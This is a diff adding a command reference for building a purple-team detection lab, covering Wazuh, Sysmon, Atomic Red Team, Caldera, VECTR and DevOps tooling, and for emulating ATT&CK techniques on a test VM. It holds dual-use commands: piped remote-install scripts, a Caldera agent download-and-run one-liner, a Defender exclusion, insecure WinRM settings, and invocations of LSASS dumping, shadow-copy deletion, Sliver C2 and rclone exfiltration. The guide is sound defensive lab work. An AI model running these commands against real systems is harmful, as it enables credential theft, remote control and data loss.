@@ -228,3 +228,449 @@ Work through them in this order - it follows the real kill chain:
 - [ ] At least one working Ansible playbook run through Rundeck
 - [ ] All 16 techniques from Chapter 10 emulated, detected, and marked on an ATT&CK Navigator layer
 - [ ] Final report(s) exported from VECTR
+
+
+---
+---
+STEPS
+
+---
+---
+
+if needed
+
+---
+---
+# Purple Team Lab 👁️ Command Reference
+*Companion to `purple-team-lab-guide.md`. Copy/paste commands, in build order. Adjust IPs, hostnames, and versions to your environment.*
+
+**Assumptions:**
+- You have one Linux host (Ubuntu 22.04+) for the SIEM/DevOps stack 👁️ call it `lab-core`.
+- You have one Windows 10/11 test VM 👁️ call it `lab-win`.
+- Docker + Docker Compose are your deployment method wherever possible (fastest to stand up and tear down).
+- Run all Linux commands as a user with `sudo` rights.
+
+---
+
+## Phase 1 👁️ Core Logging & Detection Backbone
+
+### 1.1 Install Docker (on `lab-core`)
+```bash
+sudo apt update && sudo apt install -y ca-certificates curl gnupg
+sudo install -m 0755 -d /etc/apt/keyrings
+curl -fsSL https://download.docker.com/linux/ubuntu/gpg | sudo gpg --dearmor -o /etc/apt/keyrings/docker.gpg
+sudo chmod a+r /etc/apt/keyrings/docker.gpg
+echo "deb [arch=$(dpkg --print-architecture) signed-by=/etc/apt/keyrings/docker.gpg] https://download.docker.com/linux/ubuntu $(. /etc/os-release && echo "$VERSION_CODENAME") stable" | sudo tee /etc/apt/sources.list.d/docker.list > /dev/null
+sudo apt update
+sudo apt install -y docker-ce docker-ce-cli containerd.io docker-compose-plugin
+sudo usermod -aG docker $USER
+newgrp docker
+```
+
+### 1.2 Deploy Wazuh (SIEM + EDR in one)
+```bash
+curl -sO https://packages.wazuh.com/4.9/wazuh-install.sh
+sudo bash wazuh-install.sh -a
+```
+- This installs the Wazuh indexer, manager, and dashboard in a single-node setup.
+- At the end it prints the **admin password** 👁️ save it.
+- Access the dashboard at: `https://<lab-core-IP>` (port 443)
+
+### 1.3 Install the Wazuh agent on `lab-win` (run in an elevated PowerShell prompt)
+```powershell
+Invoke-WebRequest -Uri https://packages.wazuh.com/4.x/windows/wazuh-agent-4.9.0-1.msi -OutFile $env:tmp\wazuh-agent.msi
+msiexec.exe /i $env:tmp\wazuh-agent.msi /q WAZUH_MANAGER="<lab-core-IP>" WAZUH_AGENT_NAME="lab-win"
+NET START WazuhSvc
+```
+
+### 1.4 Install Sysmon on `lab-win`
+```powershell
+Invoke-WebRequest -Uri https://download.sysinternals.com/files/Sysmon.zip -OutFile $env:tmp\Sysmon.zip
+Expand-Archive $env:tmp\Sysmon.zip -DestinationPath $env:tmp\Sysmon
+Invoke-WebRequest -Uri https://raw.githubusercontent.com/SwiftOnSecurity/sysmon-config/master/sysmonconfig-export.xml -OutFile $env:tmp\sysmonconfig.xml
+& "$env:tmp\Sysmon\Sysmon64.exe" -accepteula -i "$env:tmp\sysmonconfig.xml"
+```
+
+### 1.5 Point Wazuh agent at Sysmon logs
+On `lab-win`, edit `C:\Program Files (x86)\ossec-agent\ossec.conf` and add inside `<ossec_config>`:
+```xml
+<localfile>
+  <location>Microsoft-Windows-Sysmon/Operational</location>
+  <log_format>eventchannel</log_format>
+</localfile>
+```
+Then restart the agent:
+```powershell
+Restart-Service WazuhSvc
+```
+
+### 1.6 Verify the pipeline
+On `lab-win`, generate a test event:
+```powershell
+whoami
+```
+Then in the Wazuh dashboard (`https://<lab-core-IP>`) go to **Discover** and search for `lab-win` 👁️ you should see events arriving within ~1 minute.
+
+---
+
+## Phase 2 👁️ Atomic Testing Layer (Atomic Red Team)
+
+Run all of this on `lab-win`, in an **elevated** PowerShell prompt.
+
+### 2.1 Exclude the install path from Windows Defender first
+```powershell
+Add-MpPreference -ExclusionPath "C:\AtomicRedTeam"
+```
+
+### 2.2 Install Invoke-Atomic and the atomics test folder
+```powershell
+Set-ExecutionPolicy Bypass -Scope Process -Force
+IEX (IWR 'https://raw.githubusercontent.com/redcanaryco/invoke-atomicredteam/master/install-atomicredteam.ps1' -UseBasicParsing)
+Install-AtomicRedTeam -getAtomics
+Import-Module "C:\AtomicRedTeam\invoke-atomicredteam\Invoke-AtomicRedTeam.psd1" -Force
+```
+
+### 2.3 Core workflow for any technique (example: T1053.005)
+```powershell
+# 1. Read what it does
+Invoke-AtomicTest T1053.005 -ShowDetails
+
+# 2. Check/install prerequisites
+Invoke-AtomicTest T1053.005 -GetPrereqs
+
+# 3. Run it
+Invoke-AtomicTest T1053.005
+
+# 4. Clean up
+Invoke-AtomicTest T1053.005 -Cleanup
+```
+
+### 2.4 Optional 👁️ install AtomicTestHarnesses
+```powershell
+Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+Get-Help -Name Invoke-ATHCompiledHelp -Full
+```
+
+---
+
+## Phase 3 👁️ Automated Emulation Layer (Caldera)
+
+Run this on `lab-core` (or a separate Linux VM).
+
+### 3.1 Clone and build Caldera
+```bash
+git clone https://github.com/mitre/caldera.git --recursive
+cd caldera
+sudo docker build . -t caldera:latest
+sudo docker run -p 8888:8888 -p 7010:7010 -p 7011:7011/udp -p 7012:7012 --name caldera caldera:latest
+```
+- Dashboard: `http://<lab-core-IP>:8888`
+- Default login: `red` / (password printed in the container startup log 👁️ copy it from the terminal)
+
+### 3.2 Deploy the Sandcat agent on `lab-win`
+From the Caldera GUI: **Agents → Deploy an agent → sandcat**, select the Windows/PowerShell one-liner, e.g.:
+```powershell
+$server="http://<lab-core-IP>:8888";$url="$server/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("platform","windows");$wc.Headers.add("file","sandcat.go");$data=$wc.DownloadData($url);get-process | ? {$_.modules.filename -like "*sandcat.exe*"} | stop-process -f;rm -force "C:\Users\Public\sandcat.exe" -ea ignore;set-content -value $data -encoding byte -path "C:\Users\Public\sandcat.exe";C:\Users\Public\sandcat.exe -server $server -group red
+```
+- Confirm the agent shows "trusted" under **Agents** in the GUI within ~60 seconds.
+
+### 3.3 Run an operation
+In the GUI: **Operations → Create Operation** → select your agent group → select an adversary profile (e.g. "Signed Binary Proxy Execution" to start) → **Start**.
+- Review results live in the Operation view.
+- Export the report: **Operation → Debrief → Download**.
+
+### 3.4 Build a custom adversary profile
+GUI path: **Adversaries → Create New** → add abilities by searching ATT&CK technique IDs (e.g. T1548.002 UAC bypass, T1057 process discovery, T1047 WMI, T1136 create local user, T1490 delete shadow copies) → save and run it the same way as 3.3.
+
+---
+
+## Phase 4 👁️ Documentation & Tracking Layer (VECTR)
+
+Run this on `lab-core`.
+
+### 4.1 Clone and deploy VECTR
+```bash
+git clone https://github.com/SecurityRiskAdvisors/VECTR.git
+cd VECTR/docker-compose
+sudo docker compose -f docker-compose.trial.yml up -d
+```
+- Dashboard: `https://<lab-core-IP>:8081`
+- Default login is documented in the VECTR repo README (check for the current default credentials 👁️ they occasionally change).
+
+### 4.2 First-time setup (do this in the web UI, no CLI equivalent)
+1. **Create a database** 👁️ name it something like `purple-lab-2026`.
+2. Go to **Administration → Import Data**:
+   - Import MITRE ATT&CK: use the Enterprise ATT&CK JSON from `https://github.com/mitre/cti/raw/master/enterprise-attack/enterprise-attack.json`
+   - Import ART: use the YAML export from the ART repo (`atomic-red-team/atomics/Indexes/Indexes/index.yaml` or VECTR's documented ART bundle URL 👁️ check `docs.vectr.io` for the current link).
+3. **Administration → Campaign Templates → New Campaign** → select MITRE tactics (e.g. Initial Access, Persistence) → pull in matching ART test cases.
+4. Create an **Assessment**, attach your campaign to it.
+5. For each test case: open it, fill in Red automation variables and Blue expected detections, link a SIGMA rule if applicable.
+6. **Campaign Actions → Build Automation Runtime** → download the generated `.exe`.
+
+### 4.3 Run the generated executable on `lab-win`
+```powershell
+cd $env:USERPROFILE\Downloads
+.\<vectr-generated-file>.exe
+```
+This drops PowerShell scripts + a results JSON in the same folder.
+
+### 4.4 Import results back into VECTR
+GUI: **Campaign Actions → Import Log** → upload the generated JSON.
+Then manually check Wazuh for each test case's detection outcome and mark it in VECTR (blocked / detected / not detected).
+
+### 4.5 Export the final report
+GUI: **Assessment → Generate Report** (Word doc) and/or the high-level assessment report from the Assessment page.
+
+---
+
+## Phase 5 👁️ DevOps/Automation Backbone
+
+Run this on `lab-core`.
+
+### 5.1 Deploy GitLab CE
+```bash
+sudo docker run --detach \
+  --hostname gitlab.lab.local \
+  --publish 8443:443 --publish 8080:80 --publish 2222:22 \
+  --name gitlab \
+  --restart always \
+  --volume gitlab-config:/etc/gitlab \
+  --volume gitlab-logs:/var/log/gitlab \
+  --volume gitlab-data:/var/opt/gitlab \
+  gitlab/gitlab-ce:latest
+```
+- Wait ~5 minutes for it to initialize, then get the initial root password:
+```bash
+sudo docker exec -it gitlab grep 'Password:' /etc/gitlab/initial_root_password
+```
+- Dashboard: `http://<lab-core-IP>:8080`
+
+### 5.2 Create your first repo and pipeline
+In the GitLab UI: **New Project** → name it `detection-rules` → clone it locally:
+```bash
+git clone http://<lab-core-IP>:8080/root/detection-rules.git
+cd detection-rules
+git checkout -b develop
+mkdir sigma-rules
+curl -o sigma-rules/README.md https://raw.githubusercontent.com/SigmaHQ/sigma/master/README.md
+git add .
+git commit -m "Initial commit: seed sigma rules folder"
+git push -u origin develop
+```
+
+### 5.3 Add a basic `.gitlab-ci.yml`
+```yaml
+stages:
+  - validate
+  - deploy
+
+validate_rules:
+  stage: validate
+  script:
+    - echo "Validating Sigma rule syntax..."
+    - find sigma-rules -name "*.yml" -exec echo {} \;
+
+deploy_rules:
+  stage: deploy
+  script:
+    - echo "Deploying validated rules to SIEM (placeholder step)"
+  only:
+    - master
+```
+```bash
+git add .gitlab-ci.yml
+git commit -m "Add CI/CD pipeline"
+git push
+```
+Then open a **Merge Request** from `develop` into `master` in the GitLab UI to see the pipeline run.
+
+### 5.4 Install Terraform
+```bash
+wget -O- https://apt.releases.hashicorp.com/gpg | sudo gpg --dearmor -o /usr/share/keyrings/hashicorp-archive-keyring.gpg
+echo "deb [signed-by=/usr/share/keyrings/hashicorp-archive-keyring.gpg] https://apt.releases.hashicorp.com $(lsb_release -cs) main" | sudo tee /etc/apt/sources.list.d/hashicorp.list
+sudo apt update && sudo apt install -y terraform
+terraform -version
+```
+
+### 5.5 Minimal Terraform example (local Docker provider 👁️ safe to test with, no cloud cost)
+```bash
+mkdir ~/tf-lab && cd ~/tf-lab
+cat > main.tf << 'EOF'
+terraform {
+  required_providers {
+    docker = {
+      source  = "kreuzwerker/docker"
+      version = "~> 3.0"
+    }
+  }
+}
+
+provider "docker" {}
+
+resource "docker_image" "test_target" {
+  name = "ubuntu:22.04"
+}
+
+resource "docker_container" "test_target" {
+  name  = "tf-test-target"
+  image = docker_image.test_target.image_id
+  command = ["sleep", "infinity"]
+}
+EOF
+
+terraform init
+terraform apply -auto-approve
+# ... use the host for testing ...
+terraform destroy -auto-approve
+```
+
+### 5.6 Install Ansible
+```bash
+sudo apt update && sudo apt install -y ansible sshpass
+ansible --version
+```
+
+### 5.7 Set up SSH key auth for a Linux target
+```bash
+ssh-keygen -t ed25519 -f ~/.ssh/lab_ansible -N ""
+ssh-copy-id -i ~/.ssh/lab_ansible.pub user@<linux-target-IP>
+```
+
+### 5.8 Set up WinRM on `lab-win` (run in elevated PowerShell on lab-win)
+```powershell
+winrm quickconfig -q
+winrm set winrm/config/service/auth '@{Basic="true"}'
+winrm set winrm/config/service '@{AllowUnencrypted="true"}'
+netsh advfirewall firewall add rule name="WinRM" dir=in localport=5985 protocol=TCP action=allow
+```
+
+### 5.9 Ansible inventory + playbook
+```bash
+mkdir ~/ansible-lab && cd ~/ansible-lab
+cat > inventory.ini << 'EOF'
+[linux_targets]
+lab-linux ansible_host=<linux-target-IP> ansible_user=user ansible_ssh_private_key_file=~/.ssh/lab_ansible
+
+[windows_targets]
+lab-win ansible_host=<lab-win-IP> ansible_user=Administrator ansible_password=<password> ansible_connection=winrm ansible_winrm_transport=basic ansible_port=5985
+EOF
+
+cat > playbook.yml << 'EOF'
+- name: Basic Linux config check
+  hosts: linux_targets
+  tasks:
+    - name: Ensure a marker file exists
+      copy:
+        content: "Ansible was here\n"
+        dest: /tmp/ansible-marker.txt
+
+- name: Basic Windows config check
+  hosts: windows_targets
+  tasks:
+    - name: Ensure a marker file exists
+      win_copy:
+        content: "Ansible was here\n"
+        dest: C:\ansible-marker.txt
+EOF
+
+ansible-playbook -i inventory.ini playbook.yml
+```
+
+### 5.10 Deploy HashiCorp Vault
+```bash
+sudo docker run -d --cap-add=IPC_LOCK -p 8200:8200 \
+  --name vault \
+  -e 'VAULT_DEV_ROOT_TOKEN_ID=lab-root-token' \
+  hashicorp/vault:latest
+```
+- UI: `http://<lab-core-IP>:8200` (login with token `lab-root-token`)
+- This is dev mode only 👁️ fine for a lab, not for anything real.
+
+### 5.11 Deploy Rundeck
+```bash
+sudo docker run -d --name rundeck -p 4440:4440 \
+  -e RUNDECK_GRAILS_URL=http://<lab-core-IP>:4440 \
+  rundeck/rundeck:latest
+```
+- Dashboard: `http://<lab-core-IP>:4440` (default login `admin` / `admin` 👁️ change immediately)
+- In the UI: **New Project** → add a **Job** → Workflow step type **Script** → paste in a call to your Ansible playbook or an ART `Invoke-AtomicTest` command, e.g.:
+```bash
+ansible-playbook -i /home/user/ansible-lab/inventory.ini /home/user/ansible-lab/playbook.yml
+```
+
+---
+
+## Phase 6 👁️ Technique Emulation Commands
+
+Run these on `lab-win` in an elevated PowerShell prompt with the ART module already imported (see 2.2). Each follows: ShowDetails → GetPrereqs → run → Cleanup. Only the run command is shown below for brevity 👁️ always run `-GetPrereqs` first.
+
+```powershell
+# T1566 Phishing 👁️ handled via GoPhish, not ART. See GoPhish docs separately.
+
+# T1059.001 Command and Scripting Interpreter (PowerShell)
+Invoke-AtomicTest T1059.001 -TestNumbers 3
+
+# T1053.005 Scheduled Task
+Invoke-AtomicTest T1053.005
+
+# T1547.001 Registry Run Keys / Startup Folder
+Invoke-AtomicTest T1547.001
+
+# T1055 Process Injection (pick a specific test number after reviewing -ShowDetails)
+Invoke-AtomicTest T1055 -TestNumbers 1
+
+# T1218.011 Rundll32 (Signed Binary Proxy Execution)
+Invoke-AtomicTest T1218.011
+
+# T1003.001 LSASS Memory Dumping
+Invoke-AtomicTest T1003.001
+
+# T1018 Remote System Discovery
+Invoke-AtomicTest T1018
+
+# T1046 Network Service Scanning
+Invoke-AtomicTest T1046
+
+# T1021.002 SMB/Windows Admin Shares
+Invoke-AtomicTest T1021.002
+
+# T1560.001 Archive Collected Data
+Invoke-AtomicTest T1560.001
+
+# T1490 Inhibit System Recovery (delete shadow copies 👁️ CAUTION, test VM only)
+Invoke-AtomicTest T1490
+
+# Clean up everything you ran, one at a time
+Invoke-AtomicTest <TechniqueID> -Cleanup
+```
+
+For **T1046** discovery from a Linux attacker box instead:
+```bash
+sudo apt install -y nmap
+nmap -sV -Pn <lab-win-IP>
+```
+
+For **T1071 / T1041 (C2 + exfil)**, this requires a full C2 framework (e.g. Sliver 👁️ open source, no license needed):
+```bash
+curl https://sliver.sh/install | sudo bash
+sliver
+```
+Then follow Sliver's own documentation to generate an implant, catch a session, and issue commands/exfil test files 👁️ this is a separate mini-project, not a single command.
+
+For **T1567 exfiltration over web service** (rclone example):
+```powershell
+Invoke-WebRequest -Uri https://downloads.rclone.org/rclone-current-windows-amd64.zip -OutFile $env:tmp\rclone.zip
+Expand-Archive $env:tmp\rclone.zip -DestinationPath $env:tmp\rclone
+# then configure a remote (e.g. a test cloud storage account) with:
+# .\rclone.exe config
+```
+
+---
+
+## After Every Technique 👁️ Verification Loop
+
+1. Open Wazuh dashboard → **Discover** → filter by `agent.name: lab-win` and the relevant time window.
+2. Confirm the expected event/alert fired. If not, that's your detection gap 👁️ write or import a Sigma rule for it.
+3. Log the outcome in VECTR against the matching test case.
+4. Mark the technique as covered on your MITRE ATT&CK Navigator layer (`mitre-attack.github.io/attack-navigator`).
+5. Run the `-Cleanup` flag (ART) or equivalent so the host is reset before the next test.
